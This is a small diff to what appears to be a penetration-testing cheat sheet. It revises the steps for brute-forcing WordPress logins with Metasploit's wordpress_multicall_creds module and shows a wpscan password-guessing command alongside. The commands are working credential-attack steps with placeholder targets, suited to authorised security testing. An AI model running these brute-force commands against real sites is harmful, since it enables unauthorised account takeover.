@@ -123,10 +123,18 @@ wpscan --url URL --usernames LIST_OR_FILENAME --passwords LIST_OR_FILENAME --pas
 
 ### Metasploit
 
+1. Start `msfconsole`:
+
 ```bash
-use auxillary/scanner/http/wordpress_multicall_creds
+msfconsole
+```
+
+2. Load the `wordpress_multicall_creds` Auxiliary module and run with targeted values:
+
+```bash
+use auxiliary/scanner/http/wordpress_multicall_creds
 # Don't add protocol to rhosts! (drop http/s)
-run rhosts=IP_OR_HOSTNAME rport=PORT user_file=FILENAME pass_file=FILENAME
+run rhosts=$IP_OR_HOSTNAME rport=$PORT user_file=$FILENAME pass_file=$FILENAME
 ```
 
 ### WPXploit
